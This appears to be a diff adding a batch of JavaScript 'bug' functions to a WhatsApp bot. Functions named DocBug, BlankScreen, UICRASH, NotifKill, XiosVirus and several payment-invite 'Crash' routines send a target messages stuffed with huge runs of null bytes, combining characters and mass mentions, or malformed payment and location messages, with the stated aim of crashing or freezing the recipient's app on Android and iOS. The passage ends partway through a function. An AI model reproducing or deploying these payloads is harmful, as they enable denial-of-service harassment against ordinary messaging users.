+                  url: "https://mmg.whatsapp.net/v/t62.7119-24/30958033_897372232245492_2352579421025151158_n.enc?ccb=11-4&oh=01_Q5AaIOBsyvz-UZTgaU-GUXqIket-YkjY-1Sg28l04ACsLCll&oe=67156C73&_nc_sid=5e03e0&mms3=true",
+                  mimetype:
+                    "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+                  fileSha256: "QYxh+KzzJ0ETCFifd1/x3q6d8jnBpfwTSZhazHRkqKo=",
+                  fileLength: "9999999999999",
+                  pageCount: 1316134911,
+                  mediaKey: "45P/d5blzDp2homSAvn86AaCzacZvOBYKO8RDkx5Zec=",
+                  fileName: "neo" + "\u0000".repeat(97770),
+                  fileEncSha256: "LEodIdRH8WvgW6mHqzmPd+3zSR61fXJQMjf3zODnHVo=",
+                  directPath:
+                    "/v/t62.7119-24/30958033_897372232245492_2352579421025151158_n.enc?ccb=11-4&oh=01_Q5AaIOBsyvz-UZTgaU-GUXqIket-YkjY-1Sg28l04ACsLCll&oe=67156C73&_nc_sid=5e03e0",
+                  mediaKeyTimestamp: "1726867151",
+                  contactVcard: true,
+                },
+                hasMediaAttachment: true,
+                contentText: 'Hallo"',
+                footerText: "🆘⃢⃝⃝⃝⃝⃝△𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 🐉 𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝 ⃢🧨⃝⃝𝐂𝐫𝐮𝐬𝐨𝐫⃢🧨",
+                buttons: [
+                  {
+                    buttonId: "\u0000".repeat(170000),
+                    buttonText: {
+                      displayText: "Agler Forger Gen 16" + "\u0000".repeat(1999),
+                    },
+                    type: 1,
+                  },
+                  {
+                    buttonId: "\u0000".repeat(220000),
+                    buttonText: {
+                      displayText: "Agler Forger Gen 9" + "\u0000".repeat(1999),
+                    },
+                    type: 1,
+                  },
+                  {
+                    buttonId: "\u0000".repeat(220000),
+                    buttonText: {
+                      displayText: "neo official" + "\u0000".repeat(1999),
+                    },
+                    type: 1,
+                  },
+                ],
+                viewOnce: true,
+                headerType: 3,
+              },
+            },
+            conversionSource: "porn",
+            conversionDelaySeconds: 9999,
+            forwardingScore: 999999,
+            isForwarded: true,
+            quotedAd: {
+              advertiserName: " x ",
+              mediaType: "IMAGE",
+              caption: " x ",
+            },
+            placeholderKey: {
+              remoteJid: "13135550002@s.whatsapp.net",
+              fromMe: false,
+              id: "ABCDEF1234567890",
+            },
+            expiration: -99999,
+            ephemeralSettingTimestamp: Date.now(),
+            entryPointConversionSource: "❤️",
+            entryPointConversionApp: "💛",
+            actionLink: {
+              url: "t.me/Putra_zu",
+              buttonTitle: "🆘⃢⃝⃝⃝⃝⃝△𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 🐉 𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝 ⃢🧨⃝⃝𝐂𝐫𝐮𝐬𝐨𝐫⃢🧨",
+            },
+            disappearingMode: {
+              initiator: 1,
+              trigger: 2,
+              initiatorDeviceJid: target,
+              initiatedByMe: true,
+            },
+            groupSubject: "😼",
+            parentGroupJid: "😽",
+            trustBannerType: "😾",
+            trustBannerAction: 99999,
+            isSampled: true,
+            externalAdReply: {},
+            featureEligibilities: {
+              cannotBeReactedTo: true,
+              cannotBeRanked: true,
+              canRequestFeedback: true,
+            },
+            forwardedNewsletterMessageInfo: {
+              newsletterJid: "120363274419384848@newsletter",
+              serverMessageId: 1,
+              newsletterName: `@13135550002${"ꥈꥈꥈꥈꥈꥈ".repeat(10)}`,
+              contentType: 3,
+              accessibilityText: "kontol",
+            },
+            statusAttributionType: 2,
+            utm: {
+              utmSource: "utm",
+              utmCampaign: "utm2",
+            },
+          },
+          description: "@13135550002".repeat(2999),
+        },
+        messageContextInfo: {
+          supportPayload: JSON.stringify({
+            version: 2,
+            is_ai_message: true,
+            should_show_system_message: true,
+          }),
+        },
+      },
+    },
+  };
+  let sections = [];
+  for (let i = 0; i < 1; i++) {
+    let largeText = "\u0000".repeat(11999);
+    let deepNested = {
+      title: `Section ${i + 1}`,
+      highlight_label: `Highlight ${i + 1}`,
+      rows: [
+        {
+          title: largeText,
+          id: `\u0000`.repeat(999),
+          subrows: [
+            {
+              title: `\u0000`.repeat(999),
+              id: `\u0000`.repeat(999),
+              subsubrows: [
+                {
+                  title: `\u0000`.repeat(999),
+                  id: `\u0000`.repeat(999),
+                },
+                {
+                  title: `\u0000`.repeat(999),
+                  id: `\u0000`.repeat(999),
+                },
+              ],
+            },
+            {
+              title: `\u0000`.repeat(999),
+              id: `\u0000`.repeat(999),
+            },
+          ],
+        },
+      ],
+    };
+    sections.push(deepNested);
+  }
+  let listMessage = {
+    title: "𝙾𝚅𝙴𝚁𝙻𝙾𝙰𝙳",
+    sections: sections,
+  };
+  let msg = generateWAMessageFromContent(
+    target,
+    proto.Message.fromObject({
+      viewOnceMessage: {
+        message: {
+          messageContextInfo: {
+            deviceListMetadata: {},
+            deviceListMetadataVersion: 2,
+          },
+          interactiveMessage: proto.Message.InteractiveMessage.create({
+            contextInfo: {
+              participant: "0@s.whatsapp.net",
+              remoteJid: "status@broadcast",
+              mentionedJid: [target],
+              isForwarded: true,
+              forwardingScore: 999,
+            },
+            body: proto.Message.InteractiveMessage.Body.create({
+              text: '🆘⃢⃝⃝⃝⃝⃝△𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 🐉 𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝 ⃢🧨⃝⃝𝐂𝐫𝐮𝐬𝐨𝐫⃢🧨' + "ꦽ".repeat(29999),
+            }),
+            footer: proto.Message.InteractiveMessage.Footer.create({
+              buttonParamsJson: JSON.stringify(listMessage),
+            }),
+            header: proto.Message.InteractiveMessage.Header.create({
+              buttonParamsJson: JSON.stringify(listMessage),
+              subtitle: "🆘⃢⃝⃝⃝⃝⃝△𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 🐉 𝐎𝐯𝐞𝐫𝐥𝐨𝐚𝐝 ⃢🧨⃝⃝𝐂𝐫𝐮𝐬𝐨𝐫⃢🧨" + "\u0000".repeat(9999),
+              hasMediaAttachment: false,
+            }),
+            nativeFlowMessage:
+              proto.Message.InteractiveMessage.NativeFlowMessage.create({
+                buttons: [
+                  {
+                    name: "single_select",
+                    buttonParamsJson: "JSON.stringify(listMessage)",
+                  },
+                  {
+                    name: "call_permission_request",
+                    buttonParamsJson: "{}",
+                  },
+                  {
+                    name: "single_select",
+                    buttonParamsJson: "JSON.stringify(listMessage)",
+                  },
+                ],
+              }),
+          }),
+        },
+      },
+    }),
+    { userJid: target }
+  );
+  await naze.relayMessage(target, msg.message, {
+    messageId: msg.key.id,
+    participant: { jid: target },
+  });
+  console.log(``);
+  await naze.relayMessage(target, msg.message, {
+    messageId: msg.key.id,
+    participant: { jid: target },
+  });
+  await naze.relayMessage(target, messagePayload, {
+    additionalNodes: virtex,
+    participant: { jid: target },
+  });
+  console.log(``);
+}
+async function invc2(target, ptcp = true) {
+     let msg = await generateWAMessageFromContent(target, {
+                viewOnceMessage: {
+                    message: {
+                        interactiveMessage: {
+                            header: {
+                                title: "🐉⃝⃞⃝⃞⃝⃞⃝⃞⃝⃞⃝⃞⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃞⃞⃞⃞⃞⃞⃞⃞⃞⃞⃞⏤𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲͟͟͞͞𝐈𝐧𝐯𝐜⏤𝐕𝟑.𝟎.𝟎͟͟͞📵͞",
+                                hasMediaAttachment: false
+                            },
+                            body: {
+                                text: "neo"
+                            },
+                            nativeFlowMessage: {
+                                messageParamsJson: "",
+                                buttons: [{
+                                        name: "single_select",
+                                        buttonParamsJson: "z"
+                                    },
+                                    {
+                                        name: "call_permission_request",
+                                        buttonParamsJson: "{}"
+                                    }
+                                ]
+                            }
+                        }
+                    }
+                }
+            }, {});
+
+            await naze.relayMessage(target, msg.message, {
+                messageId: msg.key.id,
+                participant: { jid: target }
+            });
+        }
+ // end function //
+
+ // FUNC BUG TEMBUS UI SISTEM 🔥
+async function DocBug(target) {
+ let virtex = "🐉⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐃𝐨𝐜𝐁𝐮𝐠͟͟͞🐉";
+   naze.relayMessage(target, {
+     groupMentionedMessage: {
+       message: {
+        interactiveMessage: {
+          header: {
+            documentMessage: {
+              url: 'https://mmg.whatsapp.net/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0&mms3=true',
+                                    mimetype: 'application/vnd.openxmlformats-officedocument.presentationml.presentation',
+                                    fileSha256: "ld5gnmaib+1mBCWrcNmekjB4fHhyjAPOHJ+UMD3uy4k=",
+                                    fileLength: "99999999999",
+                                    pageCount: 0x9184e729fff,
+                                    mediaKey: "5c/W3BCWjPMFAUUxTSYtYPLWZGWuBV13mWOgQwNdFcg=",
+                                    fileName: virtex,
+                                    fileEncSha256: "pznYBS1N6gr9RZ66Fx7L3AyLIU2RY5LHCKhxXerJnwQ=",
+                                    directPath: '/v/t62.7119-24/30578306_700217212288855_4052360710634218370_n.enc?ccb=11-4&oh=01_Q5AaIOiF3XM9mua8OOS1yo77fFbI23Q8idCEzultKzKuLyZy&oe=66E74944&_nc_sid=5e03e0',
+                                    mediaKeyTimestamp: "1715880173",
+                                    contactVcard: true
+                                },
+                                hasMediaAttachment: true
+                            },
+                            body: {
+                                text: "🐉⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐃𝐨𝐜𝐁𝐮𝐠͟͟͞🐉" + "ꦾ".repeat(100000) + "@1".repeat(300000)
+                            },
+                            nativeFlowMessage: {},
+                            contextInfo: {
+                                mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                                groupMentions: [{ groupJid: "1@newsletter", groupSubject: "𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲" }]
+                            }
+                        }
+                    }
+                }
+            }, { participant: { jid: target } });
+        };
+async function LocaBugs(target) {
+ await naze.relayMessage(target, {
+        groupMentionedMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        locationMessage: {
+                            degreesLatitude: 0,
+                            degreesLongitude: 0
+                        },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                        text: `🐉⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐋𝐨𝐜𝐚𝐁𝐮𝐠𝐬͟͟͞🚫`+'ꦾ'.repeat(100000)
+                    },
+                    nativeFlowMessage: {},
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 5 }, () => "0@s.whatsapp.net"),
+                        groupMentions: [{ groupJid: "0@s.whatsapp.net", groupSubject: "🐉⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐋𝐨𝐜𝐚𝐁𝐮𝐠𝐬͟͟͞🚫" }]
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: target } }, { messageId: null });
+}
+ async function BlankScreen(target, Ptcp = false) {
+let virtex = "🔥⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐁𝐥𝐚𝐧𝐤𝐒𝐜𝐫𝐞𝐞𝐧͟͟͞♨️" + "ྫྷ".repeat(77777) + "@0".repeat(50000);
+			await naze.relayMessage(target, {
+					ephemeralMessage: {
+						message: {
+							interactiveMessage: {
+								header: {
+									documentMessage: {
+										url: "https://mmg.whatsapp.net/v/t62.7119-24/30958033_897372232245492_2352579421025151158_n.enc?ccb=11-4&oh=01_Q5AaIOBsyvz-UZTgaU-GUXqIket-YkjY-1Sg28l04ACsLCll&oe=67156C73&_nc_sid=5e03e0&mms3=true",
+										mimetype: "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+										fileSha256: "QYxh+KzzJ0ETCFifd1/x3q6d8jnBpfwTSZhazHRkqKo=",
+										fileLength: "9999999999999",
+										pageCount: 1316134911,
+										mediaKey: "45P/d5blzDp2homSAvn86AaCzacZvOBYKO8RDkx5Zec=",
+										fileName: "Hayolo",
+										fileEncSha256: "LEodIdRH8WvgW6mHqzmPd+3zSR61fXJQMjf3zODnHVo=",
+										directPath: "/v/t62.7119-24/30958033_897372232245492_2352579421025151158_n.enc?ccb=11-4&oh=01_Q5AaIOBsyvz-UZTgaU-GUXqIket-YkjY-1Sg28l04ACsLCll&oe=67156C73&_nc_sid=5e03e0",
+										mediaKeyTimestamp: "1726867151",
+										contactVcard: true,
+										jpegThumbnail: "https://files.catbox.moe/7mynzg.jpg",
+									},
+									hasMediaAttachment: true,
+								},
+								body: {
+									text: virtex,
+								},
+								nativeFlowMessage: {
+								name: "call_permission_request",
+								messageParamsJson: "\u0000".repeat(5000),
+								},
+								contextInfo: {
+								mentionedJid: ["0@s.whatsapp.net"],
+									forwardingScore: 1,
+									isForwarded: true,
+									fromMe: false,
+									participant: "0@s.whatsapp.net",
+									remoteJid: "status@broadcast",
+									quotedMessage: {
+										documentMessage: {
+											url: "https://mmg.whatsapp.net/v/t62.7119-24/23916836_520634057154756_7085001491915554233_n.enc?ccb=11-4&oh=01_Q5AaIC-Lp-dxAvSMzTrKM5ayF-t_146syNXClZWl3LMMaBvO&oe=66F0EDE2&_nc_sid=5e03e0",
+											mimetype: "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+											fileSha256: "QYxh+KzzJ0ETCFifd1/x3q6d8jnBpfwTSZhazHRkqKo=",
+											fileLength: "9999999999999",
+											pageCount: 1316134911,
+											mediaKey: "lCSc0f3rQVHwMkB90Fbjsk1gvO+taO4DuF+kBUgjvRw=",
+											fileName: "Bokep 18+",
+											fileEncSha256: "wAzguXhFkO0y1XQQhFUI0FJhmT8q7EDwPggNb89u+e4=",
+											directPath: "/v/t62.7119-24/23916836_520634057154756_7085001491915554233_n.enc?ccb=11-4&oh=01_Q5AaIC-Lp-dxAvSMzTrKM5ayF-t_146syNXClZWl3LMMaBvO&oe=66F0EDE2&_nc_sid=5e03e0",
+											mediaKeyTimestamp: "1724474503",
+											contactVcard: true,
+											thumbnailDirectPath: "/v/t62.36145-24/13758177_1552850538971632_7230726434856150882_n.enc?ccb=11-4&oh=01_Q5AaIBZON6q7TQCUurtjMJBeCAHO6qa0r7rHVON2uSP6B-2l&oe=669E4877&_nc_sid=5e03e0",
+											thumbnailSha256: "njX6H6/YF1rowHI+mwrJTuZsw0n4F/57NaWVcs85s6Y=",
+											thumbnailEncSha256: "gBrSXxsWEaJtJw4fweauzivgNm2/zdnJ9u1hZTxLrhE=",
+											jpegThumbnail: "https://files.catbox.moe/7mynzg.jpg",
+										},
+									},
+								},
+							},
+						},
+					},
+				},
+				Ptcp ? {
+					participant: {
+						jid: target
+					}
+				} : {}
+			);
+            console.log(chalk.red.bold('🔥⃝⃝𝐀𝐧𝐝𝐫𝐚𝐳𝐲𝐲͢𝐗 𝐁𝐥𝐚𝐧𝐤𝐒𝐜𝐫𝐞𝐞𝐧͟͟͞♨️'))
+   	};
+
+async function crashui2(target, ptcp = false) {
+    await naze.relayMessage(target, {
+        groupMentionedMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        locationMessage: {
+                            degreesLatitude: 0,
+                            degreesLongitude: 0
+                        },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                        text: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟐⃠💮⃢📵" + "ꦾ".repeat(300000)
+                    },
+                    nativeFlowMessage: {},
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 5 }, () => "1@newsletter"),
+                        groupMentions: [{ groupJid: "1@newsletter", groupSubject: " xCeZeT " }]
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: target } }, { messageId: null });
+}
+
+async function systemUi2(target, Ptcp = false) {
+    naze.relayMessage(target, {
+        ephemeralMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        locationMessage: {
+                            degreesLatitude: 0,
+                            degreesLongitude: 0
+                        },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                        text: "ꦾ".repeat(250000) + "@0".repeat(100000)
+                    },
+                    nativeFlowMessage: {
+                        messageParamsJson: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵",
+                        buttons: [
+                            {
+                                name: "quick_reply",
+                                buttonParamsJson: "{\"display_text\":\"㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵\",\"id\":\".groupchat\"}"
+                            },
+                            {
+                                name: "single_select",
+                                buttonParamsJson: {
+                                    title: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵",
+                                    sections: [
+                                        {
+                                            title: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵",
+                                            rows: []
+                                        }
+                                    ]
+                                }
+                            }
+                        ]
+                    },
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 5 }, () => "0@s.whatsapp.net"),
+                        groupMentions: [{ groupJid: "0@s.whatsapp.net", groupSubject: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵" }]
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: target }, messageId: null });
+}
+async function UICRASH(target, ptcp = true) {
+  try {
+    await naze.relayMessage(
+      target,
+      {
+        ephemeralMessage: {
+          message: {
+            interactiveMessage: {
+              header: {
+                locationMessage: {
+                  degreesLatitude: 0,
+                  degreesLongitude: 0,
+                },
+                hasMediaAttachment: true,
+              },
+              body: {
+                text:
+                  "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵⭑̤\n" +
+                  "ꦾ".repeat(920000) +
+                  "ꦽ".repeat(920000) +
+                  `@1`.repeat(920000),
+              },
+              nativeFlowMessage: {},
+              contextInfo: {
+                mentionedJid: [
+                  "1@newsletter",
+                  "1@newsletter",
+                  "1@newsletter",
+                  "1@newsletter",
+                  "1@newsletter",
+                ],
+                groupMentions: [
+                  {
+                    groupJid: "1@newsletter",
+                    groupSubject: "Vamp",
+                  },
+                ],
+                quotedMessage: {
+                  documentMessage: {
+                    contactVcard: true,
+                  },
+                },
+              },
+            },
+          },
+        },
+      },
+      {
+        participant: { jid: target },
+        userJid: target,
+      }
+    );
+  } catch (err) {
+    console.log(err);
+  }
+}
+async function crashUiV5(target, Ptcp = false) {
+    naze.relayMessage(target, {
+        ephemeralMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        locationMessage: {
+                            degreesLatitude: 0,
+                            degreesLongitude: 0
+                        },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                        text: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵" + "@0".repeat(250000) + "ꦾ".repeat(100000)
+                    },
+                    nativeFlowMessage: {
+                        buttons: [
+                            {
+                                name: "call_permission_request",
+                                buttonParamsJson: {}
+                            }
+                        ]
+                    },
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 5 }, () => "0@s.whatsapp.net"),
+                        groupMentions: [
+                            {
+                                groupJid: "0@s.whatsapp.net",
+                                groupSubject: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵"
+                            }
+                        ]
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: target }, messageId: null });
+};
+async function systemUi(target, Ptcp = false) {
+    naze.relayMessage(target, {
+        ephemeralMessage: {
+            message: {
+                interactiveMessage: {
+                    header: {
+                        locationMessage: {
+                            degreesLatitude: 0,
+                            degreesLongitude: 0
+                        },
+                        hasMediaAttachment: true
+                    },
+                    body: {
+                        text: "ꦾ".repeat(250000) + "@0".repeat(100000)
+                    },
+                    nativeFlowMessage: {},
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 5 }, () => "0@s.whatsapp.net"),
+                        groupMentions: [{ groupJid: "0@s.whatsapp.net", groupSubject: "㊙️⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐔𝐈 𝟒 ✰ 𝐂𝐫𝐚𝐬𝐡 𝐔𝐈 𝟒⃠💮⃢📵" }]
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: target },  messageId: null });
+};
+// Command handler
+async function NotifKill(target) {
+      naze.relayMessage(
+        target,
+        {
+          extendedTextMessage: {
+            text: `🔴⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐊𝐈𝐋𝐋 𝐍𝐎𝐓𝐈𝐅 ✰ 𝐔𝐈 𝐍𝐎𝐓𝐈𝐅 𝐂𝐑𝐀𝐒𝐇⃠💀⃢🛑` + "࣯ꦾ".repeat(90000),
+            contextInfo: {
+              fromMe: false,
+              stanzaId: target,
+              participant: target,
+              quotedMessage: {
+                conversation: "🔴⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃝⃤⃠⃢𝐀𝐧𝐝𝐫𝐚𝐙𝐲𝐲 𝐊𝐈𝐋𝐋 𝐍𝐎𝐓𝐈𝐅 ✰ 𝐔𝐈 𝐍𝐎𝐓𝐈𝐅 𝐂𝐑𝐀𝐒𝐇⃠💀⃢🛑" + "ꦾ".repeat(90000),
+              },
+              disappearingMode: {
+                initiator: "CHANGED_IN_CHAT",
+                trigger: "CHAT_SETTING",
+              },
+            },
+            inviteLinkGroupTypeV2: "DEFAULT",
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        },
+        {
+          messageId: null,
+        }
+      );
+    }
+
+ // FUNC BUG I-PHONE naze 🐉
+async function aipong(target) {
+await naze.relayMessage(target, {"paymentInviteMessage": {serviceType: "FBPAY",expiryTimestamp: Date.now() + 1814400000}},{ participant: { jid: target } })
+}
+async function iponcrash(target) {
+await naze.relayMessage(target, {"paymentInviteMessage": {serviceType: "FBPAY",expiryTimestamp: Date.now() + 1814400000}},{})
+sleep(200)
+await naze.relayMessage(target, {"paymentInviteMessage": {serviceType: "FBPAY",expiryTimestamp: Date.now() + 1814400000}},{ participant: { jid: target } })
+sleep(200)
+await naze.relayMessage(target, {"paymentInviteMessage": {serviceType: "FBPAY",expiryTimestamp: Date.now() + 1814400000}},{})
+}
+ 
+ // FUNC BUG IOS naze 🐉
+async function UpiCrash(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "UPI",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function VenCrash(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "VENMO",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function AppXCrash(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "CASHAPP",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function SmCrash(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "SAMSUNGPAY",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function SqCrash(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "SQUARE",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function FBiphone(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "FBPAY",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function QXIphone(target) {
+      let CrashQAiphone = "𑇂𑆵𑆴𑆿".repeat(60000);
+      await naze.relayMessage(
+        target,
+        {
+          locationMessage: {
+            degreesLatitude: 999.03499999999999,
+            degreesLongitude: -999.03499999999999,
+            name: CrashQAiphone,
+            url: "https://www.facebook.com/61557890768940/posts/pfbid02qUhvPkN9c6Nuj4tesABBEZFthgtuCjNf7B3kAnYsbmxj6te3rN8uoSSxss5gELXTl/?app=fbl",
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function QPayIos(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "PAYPAL",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function QPayStriep(target) {
+      await naze.relayMessage(
+        target,
+        {
+          paymentInviteMessage: {
+            serviceType: "STRIPE",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        }
+      );
+    }
+
+    async function QDIphone(target) {
+      naze.relayMessage(
+        target,
+        {
+          extendedTextMessage: {
+            text: "ꦾ".repeat(55000),
+            contextInfo: {
+              stanzaId: target,
+              participant: target,
+              quotedMessage: {
+                conversation: "𐎟🩸⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐐𝐃͢𝐈𝐏𝐇𝐎𝐍𝐄͢ 🐉⃝⃝𐎟" + "ꦾ࣯࣯".repeat(50000),
+              },
+              disappearingMode: {
+                initiator: "CHANGED_IN_CHAT",
+                trigger: "CHAT_SETTING",
+              },
+            },
+            inviteLinkGroupTypeV2: "DEFAULT",
+          },
+        },
+        {
+          paymentInviteMessage: {
+            serviceType: "UPI",
+            expiryTimestamp: Date.now() + 5184000000,
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        },
+        {
+          messageId: null,
+        }
+      );
+    }
+
+    //
+    async function XiosVirus(target) {
+      naze.relayMessage(
+        target,
+        {
+          extendedTextMessage: {
+            text: `𐎟🩸⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐗𝐈𝐎𝐒͢𝐕𝐈𝐑𝐔𝐒͢ 🐉⃝⃝𐎟` + "࣯ꦾ".repeat(90000),
+            contextInfo: {
+              fromMe: false,
+              stanzaId: target,
+              participant: target,
+              quotedMessage: {
+                conversation: "𐎟🩸⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐗𝐈𝐎𝐒͢𝐕𝐈𝐑𝐔𝐒͢ 🐉⃝⃝𐎟" + "ꦾ".repeat(90000),
+              },
+              disappearingMode: {
+                initiator: "CHANGED_IN_CHAT",
+                trigger: "CHAT_SETTING",
+              },
+            },
+            inviteLinkGroupTypeV2: "DEFAULT",
+          },
+        },
+        {
+          participant: {
+            jid: target,
+          },
+        },
+        {
+          messageId: null,
+        }
+      );
+    }
+
+    //===========================//
+       // FUNC BUG naze
+ async function FrezeeMsg1(target) {
+            let virtex = "𐎟🔴⃝⃝𝐀𝐍𝐃𝐑͢𝐀𝐙𝐘𝐘𒁂𝐅𝐑𝐄𝐙𝐄𝐄͢𝐅𝐔𝐍𝐂𝟏͢ 🐉⃝⃝𐎟` + ";
+
+            naze.relayMessage(target, {
+                groupMentionedMessage: {
+                    message: {
+                        interactiveMessage: {
+                            header: {
+                                documentMessage: {
